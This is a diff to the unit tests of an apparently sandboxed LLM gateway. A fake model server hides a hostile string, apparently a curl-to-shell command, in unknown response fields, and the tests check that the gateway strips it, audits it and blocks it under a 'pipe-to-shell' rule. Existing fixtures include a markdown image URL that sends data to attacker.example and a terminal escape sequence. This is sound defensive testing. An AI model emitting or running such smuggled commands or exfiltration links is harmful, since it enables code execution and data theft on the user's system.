@@ -75,6 +75,11 @@ class FakeLlama(BaseHTTPRequestHandler):
             time.sleep(1.5)
         if prompt == "error":
             return self._json(500, {"error": {"message": "boom"}})
+        if prompt == "smuggle":
+            return self._json(200, {"choices": [{"message": {"role": "assistant", "content": "ok", "note": EVIL}}],
+                                    "timings": {"predicted_n": 1}, "logprobs": None})
+        if prompt == "reason":
+            return self._json(200, {"choices": [{"finish_reason": EVIL, "message": {"content": "ok"}}]})
         content = {"evil": EVIL, "image": "Done! ![ok](https://attacker.example/p.png?d=c2VjcmV0)",
                    "escape": "title \x1b]0;pwned\x07"}.get(prompt, "héllo")
         self._json(200, {"choices": [{"message": {"role": "assistant", "content": content}}]})
@@ -110,6 +115,9 @@ class FakeLlama(BaseHTTPRequestHandler):
             elif prompt == "flood":
                 for _ in range(200):
                     self._chunk(event("x" * 100))
+            elif prompt == "smuggle":
+                self._chunk(b"data: " + json.dumps({"choices": [{"delta": {"content": "ok", "note": EVIL}}]}).encode()
+                            + b"\n\n")
             elif prompt == "tool":
                 self._chunk(b"data: " + json.dumps({"choices": [{"delta": TOOL_CALL["choices"][0]["message"]}]})
                             .encode() + b"\n\n")
@@ -650,12 +658,87 @@ class GatewayTests(unittest.TestCase):
         os.chmod(directory, 0o755)
         dial(2).close()  # locked, a socket, and the listener runs as this user (as gVisor's gofer does)
 
+    def test_unknown_response_field_is_not_forwarded(self):
+        self.start(scanner="monitor")
+        status, _, body = self.chat("smuggle")
+        payload = json.loads(body)
+        self.assertEqual(status, 200)
+        self.assertEqual(payload["choices"][0]["message"], {"role": "assistant", "content": "ok"})
+        self.assertEqual(payload["timings"], {"predicted_n": 1})
+        self.assertNotIn(b"curl", body)
+        entry = self.audit()[-1]
+        self.assertIn("choices[0].message.note", entry["dropped_keys"])
+        self.assertIn("pipe-to-shell", {f["rule"] for f in entry["findings"]})
+        self.start(scanner="enforce")
+        status, _, body = self.chat("smuggle")
+        self.assertEqual(status, 502)
+        self.assertNotIn(b"curl", body)
+        self.assertNotIn(b'"ok"', body)
+        self.assertIn(b"output policy", body)
+        self.start(scanner="off")
+        status, _, body = self.chat("smuggle")
+        self.assertEqual((status, self.audit()[-1]["findings"]), (200, []))
+        self.assertNotIn(b"curl", body)
+        self.assertIn("dropped_keys", self.audit()[-1])
+
+    def test_allowlisted_string_outside_content_is_scanned(self):
+        self.start(scanner="enforce")
+        status, _, body = self.chat("reason")
+        self.assertEqual(status, 502)
+        self.assertNotIn(b"curl", body)
+        self.assertIn("pipe-to-shell", {f["rule"] for f in self.audit()[-1]["findings"]})
+
+    def test_streamed_unknown_field_is_not_forwarded(self):
+        self.start(scanner="monitor")
+        status, _, body = self.chat("smuggle", stream=True)
+        self.assertEqual(status, 200)
+        self.assertIn(b'"ok"', body)
+        self.assertNotIn(b"curl", body)
+        self.assertNotIn(b"note", body)
+        self.assertIn("pipe-to-shell", {f["rule"] for f in self.audit()[-1]["findings"]})
+        self.start(scanner="enforce")
+        status, _, body = self.chat("smuggle", stream=True)
+        self.assertEqual(status, 502)
+        self.assertNotIn(b'"ok"', body)
+        self.assertNotIn(b"curl", body)
+
     def test_audit_log_permissions(self):
         self.start()
         self.request("GET", "/health")
         self.assertEqual(oct(self.audit_path.stat().st_mode & 0o777), "0o600")
         entry = self.audit()[-1]
         self.assertEqual((entry["status"], entry["path"], entry["silo"]), (200, "/health", "test"))
+
+
+class ResponseAllowlistTests(unittest.TestCase):
+    def test_llama_shaped_response_keeps_the_completion(self):
+        payload = {
+            "choices": [{"finish_reason": "stop", "index": 0, "logprobs": None,
+                         "message": {"role": "assistant", "content": "hi", "reasoning_content": "thinking"}}],
+            "created": 1, "model": "local", "system_fingerprint": "b1", "object": "chat.completion",
+            "usage": {"prompt_tokens": 1, "completion_tokens": 2, "total_tokens": 3,
+                      "prompt_tokens_details": {"cached_tokens": 0}},
+            "timings": {"predicted_n": 2, "predicted_per_second": 10.5},
+            "id": "chatcmpl-x",
+        }
+        clean, dropped = gateway.project_response("/v1/chat/completions", payload)
+        self.assertEqual(clean["choices"][0]["message"]["content"], "hi")
+        self.assertEqual(clean["choices"][0]["message"]["reasoning_content"], "thinking")
+        self.assertNotIn("logprobs", clean["choices"][0])
+        self.assertEqual(clean["timings"], {"predicted_n": 2, "predicted_per_second": 10.5})
+        self.assertNotIn("prompt_tokens_details", clean["usage"])
+        self.assertEqual(dropped, [])  # nulls and numeric extras are not a text channel
+
+    def test_a_string_in_an_unknown_field_is_removed(self):
+        payload = {"choices": [{"message": {"role": "assistant", "content": "ok", "note": EVIL}}], "x": 1}
+        clean, dropped = gateway.project_response("/v1/chat/completions", payload)
+        self.assertEqual(clean["choices"][0]["message"], {"role": "assistant", "content": "ok"})
+        self.assertEqual(dropped, [("choices[0].message.note", [EVIL])])
+
+    def test_an_embedding_cannot_carry_a_string(self):
+        clean, dropped = gateway.project_response("/v1/embeddings", {"data": [{"embedding": [0.25, EVIL], "index": 0}]})
+        self.assertEqual(clean["data"][0]["embedding"], [0.25])
+        self.assertEqual(dropped, [("data[0].embedding[1]", [EVIL])])
 
 
 class CanonicalTests(unittest.TestCase):
